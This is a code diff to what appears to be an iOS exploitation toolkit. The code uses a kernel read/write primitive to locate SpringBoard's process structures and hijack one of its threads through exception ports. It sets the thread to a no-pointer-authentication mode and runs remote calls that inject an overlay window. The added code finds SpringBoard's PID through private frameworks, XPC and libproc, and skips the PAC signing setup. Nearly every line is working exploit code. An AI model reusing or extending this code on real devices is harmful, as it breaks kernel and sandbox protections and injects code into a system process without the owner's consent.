@@ -2,6 +2,7 @@
 
 #import "offsets_24a94425.h"
 
+#import <CoreFoundation/CoreFoundation.h>
 #import <dlfcn.h>
 #import <errno.h>
 #import <mach/arm/thread_status.h>
@@ -214,6 +215,10 @@ static BOOL gRCDuoWorkerIOQuarantined;
 /* SpringBoard-side UIWindow pointer for the overlay, kept only as a numeric
  * address so the cleanup session can hide/release the same window. */
 static uint64_t gRCDuoOverlayWindow;
+/* SpringBoard PID discovered by the last RemoteCall session.  Reused by the
+ * stop session so it does not repeat the kernel process-list walk.  Every use
+ * is re-validated against the kernel p_comm and cleared on mismatch. */
+static pid_t gRCDuoLastSpringBoardPID = -1;
 /* Set only while krw_duo_remote_hide_overlay() runs its session. */
 static BOOL gRCDuoCleanupRequested;
 enum { RCDuoRetainedExceptionPortCapacity = 2 };
@@ -770,13 +775,12 @@ static pid_t RCTargetPIDFromArguments(void) {
     return value > 1 && value <= INT32_MAX ? (pid_t)value : -1;
 }
 
-/* Local SpringBoard PID lookup.  The kernel allproc name walk costs four
- * 16-byte bulk-read window retargets per candidate process (6-8 ANE model
- * loads, ~10 s each) and SpringBoard sits deep in the creation list, so the
- * walk alone can take minutes.  kern.proc.all is readable from this app
- * sandbox (the legacy path uses the same sysctl) and gives the exact live
- * PID; if unavailable the caller falls back to the old kernel walk. */
-static pid_t RCSpringBoardPIDFromLocalProcessList(void) {
+/* Local SpringBoard PID sources.  iOS 9+ sandbox denies sysctl kern.proc.all
+ * for other processes, so try several in-process sources and verify every
+ * candidate's kernel p_comm in the caller.  All of these are fast and
+ * harmless when denied; the caller falls back to the kernel allproc walk
+ * only if none names SpringBoard. */
+static pid_t RCSysctlSpringBoardPID(void) {
     int mib[4] = { CTL_KERN, KERN_PROC, KERN_PROC_ALL, 0 };
     size_t len = 0;
     if (sysctl(mib, 4, NULL, &len, NULL, 0) != 0 || len == 0 ||
@@ -799,20 +803,179 @@ static pid_t RCSpringBoardPIDFromLocalProcessList(void) {
         }
     }
     free(buf);
-    if (found <= 1) {
-        /* Last-ditch local check: some launches parent the app to
-         * SpringBoard.  Verify the name through libproc before trusting it. */
-        pid_t parent = getppid();
-        if (parent > 1) {
-            RCDuoProcBSDInfo info = {0};
-            if (proc_pidinfo(parent, RCProcPIDTBSDInfo, 0, &info,
-                             (int)sizeof(info)) == (int)sizeof(info) &&
-                strncmp(info.name, "SpringBoard", sizeof(info.name)) == 0) {
-                found = parent;
-            }
+    return found;
+}
+
+static pid_t RCSBSProcessIDForDisplayIdentifier(const char *identifier) {
+    if (!identifier || !*identifier) return -1;
+    static void *handle;
+    static dispatch_once_t onceToken;
+    dispatch_once(&onceToken, ^{
+        handle = dlopen(
+            "/System/Library/PrivateFrameworks/SpringBoardServices.framework/SpringBoardServices",
+            RTLD_NOW);
+    });
+    if (!handle) return -1;
+    typedef BOOL (*RCSBSLookupFn)(CFStringRef, pid_t *);
+    RCSBSLookupFn lookup =
+        (RCSBSLookupFn)dlsym(handle, "SBSProcessIDForDisplayIdentifier");
+    if (!lookup) return -1;
+    NSString *identifierString = [NSString stringWithUTF8String:identifier];
+    if (!identifierString.length) return -1;
+    pid_t pid = 0;
+    if (!lookup((__bridge CFStringRef)identifierString, &pid) || pid <= 1)
+        return -1;
+    return pid;
+}
+
+static pid_t RCXPCServicePID(const char *serviceName) {
+    if (!serviceName || !*serviceName) return -1;
+    typedef void *(*RCSXPCCreateFn)(const char *, dispatch_queue_t,
+                                    unsigned long);
+    typedef void (*RCSXPCSetHandlerFn)(void *, dispatch_queue_t,
+                                       void (^)(void *));
+    typedef void (*RCSXPCResumeFn)(void *);
+    typedef pid_t (*RCSXPCGetPidFn)(void *);
+    typedef void (*RCSXPCCancelFn)(void *);
+    typedef void (*RCSXPCReleaseFn)(void *);
+    static void *handle;
+    static dispatch_once_t onceToken;
+    dispatch_once(&onceToken, ^{
+        handle = dlopen("/usr/lib/libxpc.dylib", RTLD_NOW);
+        if (!handle)
+            handle = dlopen("/usr/lib/system/libxpc.dylib", RTLD_NOW);
+    });
+    void *source = handle ?: RTLD_DEFAULT;
+    RCSXPCCreateFn create = (RCSXPCCreateFn)dlsym(
+        source, "xpc_connection_create_mach_service");
+    if (!create)
+        create = (RCSXPCCreateFn)dlsym(RTLD_DEFAULT,
+                                       "xpc_connection_create_mach_service");
+    RCSXPCSetHandlerFn setHandler = (RCSXPCSetHandlerFn)dlsym(
+        source, "xpc_connection_set_event_handler");
+    if (!setHandler)
+        setHandler = (RCSXPCSetHandlerFn)dlsym(
+            RTLD_DEFAULT, "xpc_connection_set_event_handler");
+    RCSXPCResumeFn resume =
+        (RCSXPCResumeFn)dlsym(source, "xpc_connection_resume");
+    if (!resume)
+        resume = (RCSXPCResumeFn)dlsym(RTLD_DEFAULT,
+                                       "xpc_connection_resume");
+    RCSXPCGetPidFn getPid =
+        (RCSXPCGetPidFn)dlsym(source, "xpc_connection_get_pid");
+    if (!getPid)
+        getPid = (RCSXPCGetPidFn)dlsym(RTLD_DEFAULT,
+                                       "xpc_connection_get_pid");
+    RCSXPCCancelFn cancel =
+        (RCSXPCCancelFn)dlsym(source, "xpc_connection_cancel");
+    if (!cancel)
+        cancel = (RCSXPCCancelFn)dlsym(RTLD_DEFAULT,
+                                       "xpc_connection_cancel");
+    RCSXPCReleaseFn release =
+        (RCSXPCReleaseFn)dlsym(source, "xpc_release");
+    if (!create || !setHandler || !resume || !getPid) return -1;
+    void *connection = create(serviceName, NULL, 0);
+    if (!connection) return -1;
+    setHandler(connection,
+               dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0),
+               ^(void *event) { (void)event; });
+    resume(connection);
+    pid_t pid = -1;
+    for (int attempt = 0; attempt < 20; ++attempt) {
+        pid = getPid(connection);
+        if (pid > 1) break;
+        usleep(5000);
+    }
+    if (cancel) cancel(connection);
+    if (release) release(connection);
+    return pid > 1 ? pid : -1;
+}
+
+static pid_t RCProcListSpringBoardPID(void) {
+    typedef int (*RCProcListPidsFn)(uint32_t, uint32_t, void *, int);
+    typedef int (*RCProcNameFn)(int, char *, int);
+    static void *handle;
+    static dispatch_once_t onceToken;
+    dispatch_once(&onceToken, ^{
+        handle = dlopen("/usr/lib/libproc.dylib", RTLD_NOW);
+        if (!handle)
+            handle = dlopen("/usr/lib/system/libproc.dylib", RTLD_NOW);
+    });
+    void *source = handle ?: RTLD_DEFAULT;
+    RCProcListPidsFn listPids =
+        (RCProcListPidsFn)dlsym(source, "proc_listpids");
+    if (!listPids)
+        listPids = (RCProcListPidsFn)dlsym(RTLD_DEFAULT, "proc_listpids");
+    RCProcNameFn procName = (RCProcNameFn)dlsym(source, "proc_name");
+    if (!procName)
+        procName = (RCProcNameFn)dlsym(RTLD_DEFAULT, "proc_name");
+    if (!listPids || !procName) return -1;
+    enum { RCProcAllPids = 1 };
+    int needed = listPids(RCProcAllPids, 0, NULL, 0);
+    if (needed <= 0 || needed > 4 * 1024 * 1024) return -1;
+    pid_t *pids = malloc((size_t)needed);
+    if (!pids) return -1;
+    int bytes = listPids(RCProcAllPids, 0, pids, needed);
+    pid_t found = -1;
+    int count = bytes > 0 ? bytes / (int)sizeof(pid_t) : 0;
+    for (int i = 0; i < count; ++i) {
+        char name[32] = {0};
+        if (procName(pids[i], name, (int)sizeof(name)) > 0 &&
+            strcmp(name, "SpringBoard") == 0) {
+            found = pids[i];
+            break;
         }
     }
+    free(pids);
     return found;
+}
+
+static int RCCollectSpringBoardPIDCandidates(pid_t *candidates, int capacity,
+                                              krw_log_block_t logger) {
+    if (!candidates || capacity <= 0) return 0;
+    pid_t sysctlPID = RCSysctlSpringBoardPID();
+    pid_t parentPID = getppid();
+    pid_t sbsPID = RCSBSProcessIDForDisplayIdentifier(
+        "com.apple.springboard");
+    if (sbsPID <= 1) {
+        sbsPID = RCSBSProcessIDForDisplayIdentifier("com.apple.SpringBoard");
+    }
+    pid_t xpcPID = -1;
+    const char *xpcNames[] = {
+        "com.apple.SpringBoard",
+        "com.apple.springboard.services",
+        "com.apple.springboard",
+    };
+    for (size_t index = 0;
+         index < sizeof(xpcNames) / sizeof(xpcNames[0]); ++index) {
+        pid_t candidate = RCXPCServicePID(xpcNames[index]);
+        if (candidate > 1) {
+            xpcPID = candidate;
+            break;
+        }
+    }
+    pid_t listPID = RCProcListSpringBoardPID();
+    RCLog(logger,
+          @"RC DUO PIDLOOKUP sysctl=%d ppid=%d sbs=%d xpc=%d listpids=%d",
+          sysctlPID, parentPID, sbsPID, xpcPID, listPID);
+    int count = 0;
+#define RC_ADD_PID_CANDIDATE(value) do { \
+        pid_t _candidate = (value); \
+        if (_candidate > 1 && count < capacity) { \
+            BOOL _duplicate = NO; \
+            for (int _i = 0; _i < count; ++_i) { \
+                if (candidates[_i] == _candidate) _duplicate = YES; \
+            } \
+            if (!_duplicate) candidates[count++] = _candidate; \
+        } \
+    } while (0)
+    RC_ADD_PID_CANDIDATE(sbsPID);
+    RC_ADD_PID_CANDIDATE(xpcPID);
+    RC_ADD_PID_CANDIDATE(sysctlPID);
+    RC_ADD_PID_CANDIDATE(listPID);
+    RC_ADD_PID_CANDIDATE(parentPID);
+#undef RC_ADD_PID_CANDIDATE
+    return count;
 }
 
 static BOOL RCResolvePortKobject(uint64_t selfTask, mach_port_t name,
@@ -9403,7 +9566,8 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
     BOOL dummyMutexSafe = YES;
     BOOL guardPatched = NO, guardFieldsPatched = NO;
     BOOL injectionPatched = NO;
-    BOOL readSessionOpen = NO, postWakeRestored = NO;
+    BOOL readSessionOpen = NO, replyReadSessionOpen = NO;
+    BOOL postWakeRestored = NO;
     BOOL firstExceptionReceived = NO, firstExceptionReplied = NO;
     BOOL returnExceptionReceived = NO, returnExceptionReplied = NO;
     BOOL targetParked = NO;
@@ -9416,32 +9580,77 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
     BOOL success = NO;
 
     RCLog(logger, @"RC DUO BEGIN slide=0x%016llx", info.kernelSlide);
-    if (runOverlay && progress) progress(0);
+    if (progress) progress(0);
     pid_t springBoardPID = RCTargetPIDFromArguments();
     const char *discoverySource = "argument";
-    if (springBoardPID <= 1) {
-        springBoardPID = RCSpringBoardPIDFromLocalProcessList();
-        discoverySource = "sysctl";
-        if (springBoardPID <= 1) discoverySource = "allproc-walk";
+    BOOL explicitTargetPID = springBoardPID > 1;
+    if (!explicitTargetPID && gRCDuoLastSpringBoardPID > 1) {
+        springBoardPID = gRCDuoLastSpringBoardPID;
+        discoverySource = "cached";
     }
     if (!RCReadSessionBegin(&operationError,
                             @"remote-call discovery")) goto cleanup;
     readSessionOpen = YES;
     if (!RCResolveProcByPID(getpid(), info.kernelSlide, &selfProc,
                             &operationError)) goto cleanup;
+    BOOL targetResolved = NO;
     if (springBoardPID > 1) {
-        RCLog(logger, @"RC DUO DISCOVERY source=%s SpringBoard pid=%d",
-              discoverySource, springBoardPID);
-        if (!RCResolveProcByPID(springBoardPID, info.kernelSlide,
-                                &targetProc, &operationError)) goto cleanup;
-    } else {
-        RCLog(logger, @"RC DUO DISCOVERY source=allproc-walk (local lookup unavailable)");
+        uint64_t candidateProc = 0;
+        NSError *candidateError = nil;
+        char candidateName[17] = {0};
+        BOOL named = RCResolveProcByPID(springBoardPID, info.kernelSlide,
+                                        &candidateProc, &candidateError) &&
+            RCRead(candidateProc + o->proc_name, candidateName,
+                   sizeof(candidateName) - 1, &candidateError,
+                   @"candidate SpringBoard proc name") &&
+            strcmp(candidateName, "SpringBoard") == 0;
+        if (named) {
+            targetProc = candidateProc;
+            targetResolved = YES;
+        } else {
+            RCLog(logger,
+                  @"RC DUO PIDLOOKUP candidate=%d source=%s reject=1 name=%s",
+                  springBoardPID, discoverySource,
+                  candidateName[0] ? candidateName : "?");
+            if (gRCDuoLastSpringBoardPID == springBoardPID) {
+                gRCDuoLastSpringBoardPID = -1;
+            }
+            springBoardPID = -1;
+        }
+    }
+    if (!targetResolved && !explicitTargetPID) {
+        pid_t candidates[6] = {0};
+        int candidateCount = RCCollectSpringBoardPIDCandidates(
+            candidates, 6, logger);
+        for (int candidateIndex = 0;
+             candidateIndex < candidateCount && !targetResolved;
+             ++candidateIndex) {
+            pid_t candidatePID = candidates[candidateIndex];
+            uint64_t candidateProc = 0;
+            NSError *candidateError = nil;
+            char candidateName[17] = {0};
+            if (!RCResolveProcByPID(candidatePID, info.kernelSlide,
+                                    &candidateProc, &candidateError)) continue;
+            if (!RCRead(candidateProc + o->proc_name, candidateName,
+                        sizeof(candidateName) - 1, &candidateError,
+                        @"local candidate proc name") ||
+                strcmp(candidateName, "SpringBoard") != 0) continue;
+            targetProc = candidateProc;
+            springBoardPID = candidatePID;
+            discoverySource = "local";
+            targetResolved = YES;
+        }
+    }
+    if (!targetResolved) {
+        discoverySource = "allproc-walk";
         if (!RCResolveProcByName("SpringBoard", info.kernelSlide,
                                  &targetProc, &springBoardPID,
                                  &operationError)) {
             goto cleanup;
         }
     }
+    RCLog(logger, @"RC DUO DISCOVERY source=%s SpringBoard pid=%d",
+          discoverySource, springBoardPID);
     selfTask = selfProc + o->proc_task;
     targetTask = targetProc + o->proc_task;
     if (!RCRead32(selfTask + o->task_shared_region_slide,
@@ -9465,7 +9674,8 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
             @"kernel PID hash did not resolve SpringBoard");
         goto cleanup;
     }
-    if (runOverlay && progress) progress(1);
+    gRCDuoLastSpringBoardPID = springBoardPID;
+    if (progress) progress(1);
     targetListHead = targetTask + o->task_threads;
     if (!RCReadPointer(targetListHead, &targetThread,
                        &operationError, @"SpringBoard first thread") ||
@@ -9638,10 +9848,11 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
             (uint64_t)getpidSlide, selfSharedCacheSlide]);
         goto cleanup;
     }
-    if (!RCPreparePACSigner(selfTask, targetRopKey, targetJopKey,
-                            &pacSigner, &operationError)) {
-        goto cleanup;
-    }
+    /* The target thread is switched to the kernel NO_PTRAUTH state mode
+     * below and every delivered state is rejected unless it carries that
+     * flag, so the cooperative PAC signer is never invoked on this path.
+     * Skip its kernel key transplant and helper thread; keep only the
+     * shared-cache slide translation context. */
     pacSigner.localSharedCacheSlide = selfSharedCacheSlide;
     pacSigner.targetSharedCacheSlide = targetSharedCacheSlide;
     uint64_t targetGetpid = 0;
@@ -9649,9 +9860,8 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
             &pacSigner, (uint64_t)(uintptr_t)getpidSymbol, YES,
             &targetGetpid, &operationError, @"getpid")) goto cleanup;
     RCLog(logger,
-          @"RC DUO PAC prepared thread=0x%016llx cooperative=1 self_slide=0x%08x target_slide=0x%08x target_getpid=0x%016llx",
-          pacSigner.kernelThread, selfSharedCacheSlide,
-          targetSharedCacheSlide, targetGetpid);
+          @"RC DUO PAC skipped=no-ptrauth self_slide=0x%08x target_slide=0x%08x target_getpid=0x%016llx",
+          selfSharedCacheSlide, targetSharedCacheSlide, targetGetpid);
     if ([NSProcessInfo.processInfo.arguments
             containsObject:@"--rc-worker-getpid-preflight"]) {
         uint64_t signedPC = 0, signedLR = 0;
@@ -9793,7 +10003,21 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
         goto cleanup;
     }
 
-    if (runOverlay && progress) progress(2);
+    /* Open one bulk read session for the whole reply phase: the getpid
+     * preflight, every overlay/hide RemoteCall, guard restore and state
+     * restore all write thread_options through krw_kwrite64_observed, which
+     * removes the 1.2 s H18 control settle and the unload visibility wait
+     * from each write. */
+    NSError *replySessionError = nil;
+    replyReadSessionOpen = RCReadSessionBegin(&replySessionError,
+                                              @"reply-bulk");
+    if (replyReadSessionOpen) {
+        RCLog(logger, @"RC DUO REPLY bulk_session=begin");
+    } else {
+        RCLog(logger, @"RC DUO REPLY bulk_session=unavailable error=%@",
+              replySessionError.localizedDescription ?: @"unknown");
+    }
+    if (progress) progress(2);
     RCDuoThreadState callState = firstException.state;
     uint64_t signedPC = 0, signedLR = 0;
     BOOL noPtrauthDispatch =
@@ -9850,37 +10074,13 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
     BOOL overlayPassed = !runOverlay && !gRCDuoCleanupRequested;
     RCDuoThreadState phaseOriginalState = firstException.state;
     if (runOverlay && validReturnTrap && observedPID == springBoardPID) {
-        /* Keep a bulk read session open across the overlay RemoteCalls.  The
-         * worker's Write64 op then takes krw_kwrite64_observed: both ANE
-         * carriers are still loaded, but HostStatistics polling observes the
-         * store in milliseconds and immediately acknowledges the unload,
-         * dropping the fixed 1.2 s H18 control settle and the visibility
-         * timeout wait from every thread_options clear. */
-        NSError *overlaySessionError = nil;
-        BOOL overlayReadSession =
-            RCReadSessionBegin(&overlaySessionError, @"overlay-bulk");
-        if (overlayReadSession) {
-            RCLog(logger, @"RC DUO OVERLAY bulk_session=begin");
-        } else {
-            RCLog(logger, @"RC DUO OVERLAY bulk_session=unavailable error=%@",
-                  overlaySessionError.localizedDescription ?: @"unknown");
-        }
         overlayPassed = RCDuoRunOverlay(
             &pacSigner, targetThread, targetOriginalOptions, exceptionPort,
             &returnException, &pendingActive, progress, logger,
             &operationError);
-        if (overlayReadSession) {
-            NSError *overlaySessionEndError = nil;
-            if (RCReadSessionEnd(&overlaySessionEndError, @"overlay-bulk")) {
-                RCLog(logger, @"RC DUO OVERLAY bulk_session=end");
-            } else {
-                RCLog(logger, @"RC DUO OVERLAY bulk_session=end_failed error=%@",
-                      overlaySessionEndError.localizedDescription ?: @"unknown");
-                if (!operationError) operationError = overlaySessionEndError;
-            }
-        }
     } else if (gRCDuoCleanupRequested && validReturnTrap &&
                observedPID == springBoardPID) {
+        if (progress) progress(3);
         overlayPassed = RCDuoRunHideOverlay(
             &pacSigner, targetThread, targetOriginalOptions, exceptionPort,
             &returnException, &pendingActive, logger, &operationError);
@@ -9889,7 +10089,7 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
             @"remote getpid preflight returned %d, expected %d",
             observedPID, springBoardPID]);
     }
-    if (runOverlay && progress) progress(6);
+    if (progress) progress(6);
     returnExceptionReplied = !pendingActive;
     if (pendingActive) {
         returnExceptionReceived = YES;
@@ -9988,6 +10188,16 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
     success = YES;
 
 cleanup:
+    if (replyReadSessionOpen) {
+        NSError *replySessionError = nil;
+        if (RCReadSessionEnd(&replySessionError,
+                             @"reply-bulk cleanup")) {
+            replyReadSessionOpen = NO;
+            RCLog(logger, @"RC DUO REPLY bulk_session=end");
+        } else if (!operationError) {
+            operationError = replySessionError;
+        }
+    }
     if (readSessionOpen) {
         NSError *sessionError = nil;
         if (RCReadSessionEnd(&sessionError,
@@ -10152,9 +10362,10 @@ BOOL krw_duo_remote_call(void (^progress)(NSInteger),
     return RCRunDuoRemoteCall(YES, progress, NULL, logger, error);
 }
 
-BOOL krw_duo_remote_hide_overlay(krw_log_block_t logger, NSError **error) {
+BOOL krw_duo_remote_hide_overlay(void (^progress)(NSInteger stage),
+                                 krw_log_block_t logger, NSError **error) {
     gRCDuoCleanupRequested = YES;
-    BOOL ok = RCRunDuoRemoteCall(NO, nil, NULL, logger, error);
+    BOOL ok = RCRunDuoRemoteCall(NO, progress, NULL, logger, error);
     gRCDuoCleanupRequested = NO;
     return ok;
 }
